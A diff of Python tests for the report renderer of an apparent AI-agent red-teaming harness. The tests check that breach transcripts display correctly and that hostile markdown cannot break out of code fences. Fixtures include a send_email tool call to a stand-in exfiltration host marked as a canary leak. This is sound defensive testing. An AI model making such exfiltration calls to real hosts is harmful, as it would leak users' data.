@@ -1,5 +1,6 @@
 from app.reporting.markdown import render_report
 from app.reporting.metrics import compute_mode_metrics
+from app.reporting.summaries import ToolCallSummary
 from app.schemas.outcomes import NodeOutcome, Objective
 from tests.fakes.report_builders import SAMPLE, breach_node, node, report_data, run
 
@@ -47,9 +48,9 @@ def test_transcript_section_contents() -> None:
     text = render_report(SAMPLE, compute_mode_metrics(SAMPLE), [breach_node("go now")])
     assert "### Transcript" in text
     assert (
-        "send_email({'to': 'bish1@exfil.example.com'}) -> CANARY_EXFILTRATION" in text
+        'send_email({"to": "bish1@exfil.example.com"}) -> CANARY_EXFILTRATION' in text
     )
-    assert "lookup_order({'order_id': 'ORD-5501'}) -> allowed" in text
+    assert 'lookup_order({"order_id": "ORD-5501"}) -> allowed' in text
     assert "go now" in text
     assert "leaked the canary" in text
 
@@ -75,7 +76,7 @@ def test_free_text_cannot_inject_headings() -> None:
     assert fenced_critique in chr(10).join(lines)
     assert "# b" not in lines
     assert "- Tactic: a # b" in lines
-    assert "- send_email({'to': 'bish1@exfil.example.com'}) -> V ## c" in lines
+    assert '- send_email({"to": "bish1@exfil.example.com"}) -> V ## c' in lines
 
 
 def test_negative_overhead_renders_sign() -> None:
@@ -86,3 +87,17 @@ def test_negative_overhead_renders_sign() -> None:
         ]
     )
     assert "| -3 ms |" in render_report(data, compute_mode_metrics(data), [])
+
+
+def test_tool_argument_link_only_inside_fence() -> None:
+    hostile = "[x](http://exfil.example.com)"
+    item = breach_node()
+    item.tool_calls[0] = ToolCallSummary("send_email", {"body": hostile}, None)
+    lines = render_report(SAMPLE, compute_mode_metrics(SAMPLE), [item]).split(chr(10))
+    fenced_now = False
+    for line in lines:
+        if line.startswith("```"):
+            fenced_now = not fenced_now
+        elif hostile in line:
+            assert fenced_now
+    assert hostile in chr(10).join(lines)
